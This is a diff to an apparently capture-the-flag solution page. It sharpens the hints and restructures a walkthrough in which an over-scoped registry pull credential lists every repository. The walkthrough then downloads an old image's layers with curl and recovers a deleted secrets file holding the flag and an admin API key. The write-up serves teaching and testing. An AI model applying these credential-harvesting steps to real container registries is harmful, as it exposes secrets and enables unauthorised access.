@@ -7,13 +7,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (20 points in CTFd)"
-    What else can you pull?
+    The pull credential in `player/generated/agent-bundle.md` is meant for the agent's image only. Use it to ask the registry what else it holds, with `GET /v2/_catalog`.
 
 ??? tip "Hint 2 (50 points in CTFd)"
-    Ask the registry for its catalog.
+    The credential reads every repository, `cell/api` too, and that has an older tag, `1.8`. The history in its image config shows a layer that adds the cell's bootstrap secrets and a later one that deletes them; a deleted file stays in the layer that added it.
 
 ??? tip "Hint 3 (100 points in CTFd)"
-    Unpack the layers of the cell's image.
+    Download the layers of `cell/api:1.8` from `/v2/cell/api/blobs/<digest>` and read `app/seed/hoppa.env` from layer 4. Its approval code is the flag, and its `ADMIN_API_KEY` opens the next challenges.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F11</dd>
@@ -63,6 +63,8 @@ deletes it:
 
 ## Normal behaviour
 
+### Check what the credential may do
+
 The bundle's credential pulls the agent image and cannot push:
 
 ```bash
@@ -82,6 +84,8 @@ catalog, no login  401
 
 ## Exploit
 
+### List every repository
+
 Ask the registry what else there is:
 
 ```bash
@@ -94,7 +98,11 @@ curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/tags/list" | jq -c .
 {"name":"cell/api","tags":["1.8","1.9"]}
 ```
 
-An older tag of the cell's API. Its config records how each layer was built:
+The list is not limited to the agent's image, and `cell/api` has an older tag, `1.8`.
+
+### Read how the old image was built
+
+An image's config records how each layer was made:
 
 ```bash
 MANIFEST=$(curl -s -u "$AUTH" -H "$OCI" "$REGISTRY/v2/cell/api/manifests/1.8")
@@ -110,8 +118,12 @@ COPY seed/hoppa.env /app/seed/hoppa.env
 RUN python -m app.bootstrap --env /app/seed/hoppa.env && rm /app/seed/hoppa.env
 ```
 
-The `rm` in the last step only adds a layer that marks the file deleted. Download the layers and
-look for the seed folder:
+The fourth layer adds `hoppa.env`. The `rm` in the last step only adds a layer that marks the file
+deleted.
+
+### Download its layers
+
+Get the layers one by one and look for the seed folder:
 
 ```bash
 L=$(mktemp -d)
@@ -131,8 +143,11 @@ layer 4: 3 entries  app/seed/hoppa.env
 layer 5: 3 entries  app/seed/.wh.hoppa.env
 ```
 
-Layer 5 holds a whiteout, `.wh.hoppa.env`, which hides the file in a running container. Layer 4
-still has it:
+Layer 5 holds a whiteout, `.wh.hoppa.env`, which hides the file in a running container.
+
+### Read the deleted file
+
+Layer 4 still has it:
 
 ```bash
 tar -xzOf "$L/layer4.tar.gz" app/seed/hoppa.env
@@ -148,8 +163,12 @@ BOOTSTRAP_TICKET=OPS-1187
 BOOTSTRAP_APPROVAL=PIPE{one_registry_…}
 ```
 
-The approval code is the flag. The Admin key opens the next challenges. It still works, because
-nobody rotated it after the image was built:
+The approval code is the flag.
+
+### Try the Admin key
+
+The Admin key opens the next challenges. It still works, because nobody rotated it after the image
+was built:
 
 ```bash
 ADMIN=$(tar -xzOf "$L/layer4.tar.gz" app/seed/hoppa.env | sed -n 's/^ADMIN_API_KEY=//p')
